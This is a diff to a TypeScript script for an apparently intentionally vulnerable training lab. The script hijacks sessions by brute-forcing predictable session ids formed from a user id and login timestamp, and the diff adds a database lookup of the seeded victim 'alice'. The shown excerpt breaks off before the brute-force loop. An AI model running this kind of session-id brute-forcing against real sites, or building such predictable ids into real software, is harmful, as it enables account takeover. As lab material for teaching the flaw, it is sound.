@@ -1,13 +1,28 @@
 // Session hijack via predictable id. Demonstrates VULN #3.
 // Strategy: session id = base64(`${userId}.${Date.now()}`). Knowing the
 // approximate login time + userId, brute force the millisecond.
+import { PrismaClient } from "@prisma/client";
+
 const BASE = process.env.BASE_URL ?? "http://localhost:3000";
-const userId = parseInt(process.argv[2] ?? "2", 10); // alice = id 2 by default seed
+const argUserId = process.argv[2];
 const windowMs = parseInt(process.argv[3] ?? "60000", 10);
 
-console.log(`[hijack] userId=${userId} window=${windowMs}ms (back from now)`);
+async function resolveUserId(): Promise<number> {
+  if (argUserId) return parseInt(argUserId, 10);
+  // Default: look alice up so re-seeded ids don't break the lab.
+  const prisma = new PrismaClient();
+  try {
+    const u = await prisma.user.findUnique({ where: { username: "alice" } });
+    if (!u) throw new Error("alice not found in DB — run `npm run seed` first.");
+    return u.id;
+  } finally {
+    await prisma.$disconnect();
+  }
+}
 
 async function main() {
+  const userId = await resolveUserId();
+  console.log(`[hijack] userId=${userId} window=${windowMs}ms (back from now)`);
   const now = Date.now();
   let tried = 0;
 
